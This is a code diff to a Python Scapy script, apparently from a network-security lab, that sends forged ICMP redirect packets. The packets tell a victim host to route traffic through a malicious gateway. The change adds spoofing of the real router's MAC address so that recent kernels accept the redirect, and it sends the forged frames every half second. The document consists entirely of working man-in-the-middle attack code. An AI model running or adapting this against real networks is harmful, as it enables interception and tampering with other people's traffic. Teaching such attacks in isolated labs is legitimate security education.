@@ -7,7 +7,7 @@ import sys
 import threading
 import time
 
-from scapy.all import ICMP, IP, Raw, send, sniff
+from scapy.all import ICMP, IP, Ether, Raw, getmacbyip, send, sendp, sniff
 
 VICTIM = "10.9.0.5"
 DEST = "192.168.60.5"
@@ -32,10 +32,22 @@ stop = False
 def redirect():
     # type=5 (redirect), code=1 (redirect pour l'hote). gw = routeur malveillant.
     # Le paquet encapsule ip2 doit ressembler au trafic qui a declenche la redirection.
-    pkt = IP(src=REAL_GW, dst=VICTIM) / ICMP(type=5, code=1, gw=MAL_GW) / \
+    l3 = IP(src=REAL_GW, dst=VICTIM) / ICMP(type=5, code=1, gw=MAL_GW) / \
         IP(src=VICTIM, dst=DEST) / ICMP()
+    # On usurpe aussi la MAC source du routeur legitime (niveau 2) : les noyaux
+    # recents verifient la coherence L2 de la redirection.
+    vmac = gmac = None
+    try:
+        vmac = getmacbyip(VICTIM)
+        gmac = getmacbyip(REAL_GW)
+    except Exception:
+        pass
+    frame = (Ether(src=gmac, dst=vmac) / l3) if (vmac and gmac) else None
     while not stop:
-        send(pkt, verbose=0)
+        if frame is not None:
+            sendp(frame, iface="eth0", verbose=0)
+        else:
+            send(l3, verbose=0)
         time.sleep(0.5)
 
 
